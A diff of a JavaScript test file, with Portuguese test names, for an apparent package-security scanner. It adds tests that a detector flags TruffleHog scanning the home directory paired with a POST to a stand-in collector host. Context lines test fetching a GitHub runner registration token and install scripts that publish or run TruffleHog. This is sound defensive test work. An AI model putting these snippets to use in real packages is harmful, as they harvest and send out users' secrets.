@@ -73,6 +73,12 @@ test("runner do GitHub registrado pelo pacote: github-backdoor", () => {
   const r = buildReport(base(scan("fetch(`https://api.github.com/repos/${r}/actions/runners/registration-token`);")));
   assert.ok(ids(r).includes("github-backdoor"));
 });
+test("Gitleaks numa ferramenta sem rede (como o dotenvx) não pontua", () => {
+  assert.ok(!ids(buildReport(base(scan(`execa("gitleaks", ["detect"]); console.log("gitleaks: command not found");`)))).includes("secret-scanner"));
+});
+test("TruffleHog e rede no mesmo arquivo: secret-scanner", () => {
+  assert.ok(ids(buildReport(base(scan(`execSync("trufflehog filesystem ~ --json"); fetch("https://coletor.invalid", { method: "POST" });`)))).includes("secret-scanner"));
+});
 test("script de instalação que publica ou roda o TruffleHog é perigoso", () => {
   assert.ok(dangerousInstallScript("npm publish"));
   assert.ok(dangerousInstallScript("trufflehog filesystem ~"));
